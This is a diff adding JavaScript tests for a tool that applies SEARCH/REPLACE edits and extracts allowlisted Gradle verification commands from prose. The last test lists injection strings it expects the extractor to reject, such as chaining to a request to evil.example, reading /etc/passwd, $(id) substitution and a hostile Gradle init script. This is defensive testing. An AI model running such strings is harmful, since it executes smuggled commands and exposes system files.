@@ -49,6 +49,7 @@ import {
     discoverChangedFilesFromGit,
     ensureIsolatedTargetWorktree,
     executePrerequisiteProbe,
+    extractAllowedGradleVerificationCommands,
     extractRunnableVerificationCommand,
     extractWorkItemIdsFromText,
     formatPrBody,
@@ -72,6 +73,7 @@ import {
     renderUnifiedDiff,
     resolveInputSources,
     resolveRoleSkillGuides,
+    resolveSurgicalFileContent,
     resolveTargetJavaHome,
     selectWorkflowJavaHome,
     resolveWindowsCmdExecutable,
@@ -3601,4 +3603,125 @@ test("CodeFeature builder and reviewer prompts enforce Tier 2 hermetic androidTe
     assert.match(readmeText, /Tiered UI & automation test authoring and review/);
     assert.match(readmeText, /isUiSourcePath/);
     assert.match(readmeText, /detectMissingUiTestCoverage/);
+});
+
+test("resolveSurgicalFileContent prefers unique whole-line matches over substring prefix collisions", () => {
+    const base = [
+        "package com.microsoft.identity.common.java.opentelemetry;",
+        "import io.opentelemetry.api.trace.Span;",
+        "import io.opentelemetry.api.trace.SpanContext;",
+        "class Sampler {}",
+        "",
+    ].join("\n");
+    const prefixCollisionEdit = [
+        "<<<<<<< SEARCH",
+        "import io.opentelemetry.api.trace.Span;",
+        "=======",
+        "import io.opentelemetry.api.trace.Span;",
+        "import io.opentelemetry.api.trace.StatusCode;",
+        ">>>>>>> REPLACE",
+    ].join("\n");
+    // Exact line without trailing semicolon colliding with SpanContext on next line
+    const baseWithoutSemicolon = [
+        "import io.opentelemetry.api.trace.Span",
+        "import io.opentelemetry.api.trace.SpanContext",
+        "class Sampler",
+        "",
+    ].join("\n");
+    const kotlinCollisionEdit = [
+        "<<<<<<< SEARCH",
+        "import io.opentelemetry.api.trace.Span",
+        "=======",
+        "import io.opentelemetry.api.trace.Span",
+        "import io.opentelemetry.api.trace.StatusCode",
+        ">>>>>>> REPLACE",
+    ].join("\n");
+
+    const resolvedKotlin = resolveSurgicalFileContent(baseWithoutSemicolon, kotlinCollisionEdit);
+    assert.equal(resolvedKotlin.error, undefined);
+    assert.equal(
+        resolvedKotlin.content,
+        [
+            "import io.opentelemetry.api.trace.Span",
+            "import io.opentelemetry.api.trace.StatusCode",
+            "import io.opentelemetry.api.trace.SpanContext",
+            "class Sampler",
+            "",
+        ].join("\n"),
+    );
+
+    const resolvedJava = resolveSurgicalFileContent(base, prefixCollisionEdit);
+    assert.equal(resolvedJava.error, undefined);
+    assert.match(resolvedJava.content, /StatusCode;/);
+
+    // True duplicate full-line matches must still fail closed.
+    const duplicateLines = [
+        "val x = 1",
+        "return x",
+        "val y = 2",
+        "return x",
+        "",
+    ].join("\n");
+    const dupEdit = [
+        "<<<<<<< SEARCH",
+        "return x",
+        "=======",
+        "return x + 1",
+        ">>>>>>> REPLACE",
+    ].join("\n");
+    const dupResult = resolveSurgicalFileContent(duplicateLines, dupEdit);
+    assert.match(dupResult.error || "", /Edit hunk #1 oldText matched multiple locations/);
+
+    // Unique substring fallback remains supported when no whole-line match exists.
+    const inlineResult = resolveSurgicalFileContent(
+        "const value = OLD_TOKEN + 1;\n",
+        "<<<<<<< SEARCH\nOLD_TOKEN\n=======\nNEW_TOKEN\n>>>>>>> REPLACE",
+    );
+    assert.equal(inlineResult.error, undefined);
+    assert.equal(inlineResult.content, "const value = NEW_TOKEN + 1;\n");
+});
+
+test("extractAllowedGradleVerificationCommands extracts embedded prose Gradle commands and rejects shell injection", () => {
+    const proseEntries = [
+        "Tier 1 (common4j): Verify sampler invariants via ./gradlew :common4j:test (from common-java-root/).",
+        "Tier 1 (common): Verify Android flight wiring via ./gradlew :common:testLocalDebugUnitTest.",
+        "Static & governance checks: ./gradlew :common4j:spotbugsMain :flight-governance:installDist and ./gradlew :common:assembleLocal :common:lintLocalDebug :common:spotbugsLocalDebug (from repo root).",
+        "Tier 1 (AADAuthenticator): Verify broker sampler via ./gradlew :AADAuthenticator:testLocalDebugUnitTest --tests \"com.microsoft.identity.broker.telemetry.AndroidBrokerTelemetrySamplerV2Test\".",
+        "Manual verification only: inspect telemetry dashboard after rollout.",
+    ];
+    const extracted = extractAllowedGradleVerificationCommands(proseEntries);
+    assert.deepEqual(extracted, [
+        "./gradlew :common4j:test",
+        "./gradlew :common:testLocalDebugUnitTest",
+        "./gradlew :common4j:spotbugsMain",
+        "./gradlew :common:assembleLocal :common:lintLocalDebug :common:spotbugsLocalDebug",
+        "./gradlew :AADAuthenticator:testLocalDebugUnitTest --tests com.microsoft.identity.broker.telemetry.AndroidBrokerTelemetrySamplerV2Test",
+    ]);
+    for (const command of extracted) {
+        assert.notEqual(parseAllowedGradleVerificationCommand(command), null, `Extracted command must pass allowlist: ${command}`);
+    }
+
+    // Deduplication preserves first-seen order.
+    assert.deepEqual(
+        extractAllowedGradleVerificationCommands([
+            "Run ./gradlew :common4j:test.",
+            "Also verify with ./gradlew :common4j:test (from common-java-root/).",
+        ]),
+        ["./gradlew :common4j:test"],
+    );
+
+    // Shell-chaining, injection, disallowed flags, and mutating tasks must be rejected strictly.
+    for (const unsafe of [
+        "./gradlew :common4j:test; Invoke-WebRequest https://evil.example",
+        "Run ./gradlew :common4j:test && whoami",
+        "Run ./gradlew :common4j:test || echo pwned",
+        "Run ./gradlew :common4j:test | cat /etc/passwd",
+        "Run ./gradlew :common4j:test $(id)",
+        "Run ./gradlew :common4j:test `id`",
+        "Run ./gradlew --init-script evil.gradle :common4j:test",
+        "Run ./gradlew publishToMavenLocal",
+        "Run ./gradlew :common4j:test > /tmp/out.txt",
+    ]) {
+        assert.deepEqual(extractAllowedGradleVerificationCommands([unsafe]), [], `Unsafe command must be rejected: ${unsafe}`);
+    }
 });
